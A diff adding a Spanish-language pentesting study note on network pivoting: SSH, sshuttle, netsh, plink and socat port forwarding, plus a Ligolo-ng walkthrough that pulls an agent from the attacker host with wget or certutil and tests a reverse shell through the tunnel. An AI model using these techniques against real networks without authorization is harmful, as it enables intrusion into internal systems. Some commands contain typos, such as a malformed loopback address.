@@ -1,0 +1,213 @@
+
+### Local Port
+
+```bash
+ssh -L 5432:10.4.50.215:5432 user@192.168.50.63
+````
+
+Remote Port Forwarding (`-R`)
+
+ssh -R 8080:127.0.0.1:80 user@192.168.50.63
+
+### C. Dynamic Port Forwarding
+
+```
+ssh -D 9050 user@192.168.50.63
+```
+
+### D. Remote Dynamic Port Forwarding
+
+```
+ssh -R 9050 user@192.168.118.4
+```
+
+
+ SSHUTTLE (VPN sobre SSH)
+
+```
+sshuttle -r user@192.168.50.63 10.4.50.0/24
+```
+
+
+Herramientas para Windows
+
+# Crear Redirección (Ej: Puerto 4455 en Pivot -> 3389 RDP en Objetivo)
+
+```
+netsh interface portproxy add v4tov4 listenport=4455 listenaddress=0.0.0.0 connectport=3389 connectaddress=10.4.50.215
+```
+
+# Listar reglas activas
+
+```
+netsh interface portproxy show all
+```
+
+# Eliminar regla
+
+```
+netsh interface portproxy delete v4tov4 listenport=4455 listenaddress=0.0.0.
+```
+
+
+
+# Eliminar regla
+
+```
+netsh interface portproxy delete v4tov4 listenport=4455 listenaddress=0.0.0.0
+```
+
+# Remote Forwarding para sacar el puerto 445 de un servidor interno hacia Kali
+
+```
+plink.exe -R 4445:10.4.50.215:445 -l root -pw password 192.168.118.4
+```
+
+
+# Redirigir puerto para acceso a PostgreSQL interno
+
+```
+socat TCP-LISTEN:2345,fork,reuseaddr TCP:10.4.50.215:5432
+```
+
+# Redirigir puerto para acceso a SSH interno
+
+```
+socat TCP-LISTEN:2222,fork,reuseaddr TCP:10.4.50.215:22
+```
+
+
+
+
+
+
+
+# Ligolo pivoting
+
+
+![[Pasted image 20260320113536.png]]
+Ejecutable que actua como proxy en maquina atacante (Kali linux) y ejecutable que actua como agente en maquina intermedia de puente, todo eso aqui https://github.com/Nicocha30/ligolo-ng
+
+
+![[Pasted image 20260320110357.png]]
+
+1. Crear interfaz de red en modo tunel, llamada ligolo
+	En maquina atacante:
+sudo ip tuntap add user $USER mode tun ligolo
+![[Pasted image 20260320111300.png]]
+
+![[Pasted image 20260320111242.png]]
+
+
+2. ahora toca levantar la interfaz de red que hemos creado
+sudo ip link set ligolo up
+![[Pasted image 20260320111407.png]]
+
+si lo pongo en down al final se desactiva
+
+Con **watch -n 1 ip a** puedo ver en tiempo real las interfaces de red
+y con watch -n 1 ip route puedo ver la tabla de enrutamiento
+![[Pasted image 20260320111752.png|697]]
+
+esta tabla de enrutamientos estara vacia normal asi.
+
+3. Añadir una ruta hacia elk segmento de red que queremos llegar a traves del dispositivo de red de la interfaz que acabamos de crear llamada "ligolo"
+
+
+sudo ip route add 192.168.1.0/24 dev ligolo
+![[Pasted image 20260320112234.png]]
+
+una vez lo hacemos se añade a la tabla de enrutamiento
+![[Pasted image 20260320112223.png|697]]
+
+4. Una vez tenemos esto debemos darle permisos al proxy 
+	haciendo **chmod +x proxy**
+	y para ejecutarlo **./proxy -selfcert**
+
+
+![[Pasted image 20260320113341.png|697]]
+
+5. Una vez hecho esto todo hecho desde el lado proxy, ahora tendriamos que conectarnos por ssh a la maquina de salto a la ip a la cual nosotros si tenemos acceso, 
+![[Pasted image 20260320121210.png]]
+
+y no tenemos que mover al directorio /tmp 
+
+![[Pasted image 20260320121305.png]]
+
+6. Ahora tendremos que pasarnos el ejectutable del agente a la maquina intermediaria.
+
+**python3 -m http.server 80** en maquina atacante donde tenemos el archivo
+
+y en maquina intermedia linux **wget http://ipkali/agente**
+
+y en windows seria **certutil -urlcache -f http://<TU_IP_KALI>/agent.exe agent.exe**
+
+![[Pasted image 20260320121436.png]]
+
+8. Le damos permisos al ejecutable agent
+chmod +x agent
+
+![[Pasted image 20260320121821.png]]
+
+9. Ahora tendremos que conectarnos al ligolo que como vemos aqui en la foto por cualquier tipo de red por el puerto 11601
+![[Pasted image 20260320121917.png]]
+
+10.  En el intermedio nos contectamos mediante el comando
+**./agent -connect ip_kalitacante:11601 -ignore-cert**
+
+![[Pasted image 20260320122107.png]]
+
+
+11. Una vez conectado, para crear el tunel, en el ligolo tenemos que poner 
+**session**
+
+![[Pasted image 20260320122236.png]]
+ 
+ y le damos enter para seleccionarla, y vemos que se aplica, y a su vez ponemos el comando **start**
+
+![[Pasted image 20260320122359.png]]
+
+
+y con eso ya tendriamos acceso a la segunda ip de la maquina intermediaria
+![[Pasted image 20260320122455.png]]
+
+que es la 192.168.1.101
+
+![[Pasted image 20260320122520.png]]
+
+y tambien tendriamos acceso a la maquina destino que se encuentra en otra interfaz de red 
+![[Pasted image 20260320122611.png]]
+
+12. Nosotros tenemos acesso a ella, pero ella a nosotros no, en caso de pasarnos archivos, reverse shell y tal seria problemas, por lo que tendremos que hacer un port forwarding.
+13. Tendriamos que hacer desde ligolo, esto hace que todo el trafico que reciba la maquina del intermedio de salto, la webserver, lo va a redirigir al localhost de la maquina atacante kali linux por el puerto 80, por lo que si ahora queremos pasar un archivo de mi kali a la maquina destino ultima, lo podemos hacer.
+
+
+**listener_add --addr 0.0.0.0:8080 --to 127.0.0.0.1:80**
+
+luego para verlo 
+
+**listener_list**
+
+
+![[Pasted image 20260320123338.png]]
+
+15. Queremos pasar un archivo de la maquina kali a la ultima, administrator de nombre.
+16. Creamos un archivo cualquiera de prueba con touch test.txt de ejemplo, si levantamos un server y intentamos traerlo con wget a la ip kali, no funciona ya que no tiene acceso, pero si lo hacemos a la segunda interfaz de la intermedia, ahi si podriamos.
+![[Pasted image 20260320123740.png]]
+
+17. ahora vamos a probarlo a pasarnos una reverser shell, en vez de un archivo.
+Nos ponemos enj escucha abajo en nuestro kali normal, y arriba un netcat basico con la ip de salto
+
+![[Pasted image 20260320124108.png]]
+
+una vez terminado, para limpiarlo todo, cerramos agente y ligolo pero deja rastro tanto la interfaz de red creada como la de enrutamiento, tendriamos que hacer 
+
+sudo ip route del 192.168.1.0/24 dev ligolo
+
+que es el redireccionamiento que hicimos 
+![[Pasted image 20260320124825.png]]
+
+y para eliminar la interfaz de red creada hacemos 
+**sudo ip link del ligolo**
+
+![[Pasted image 20260320124933.png]]
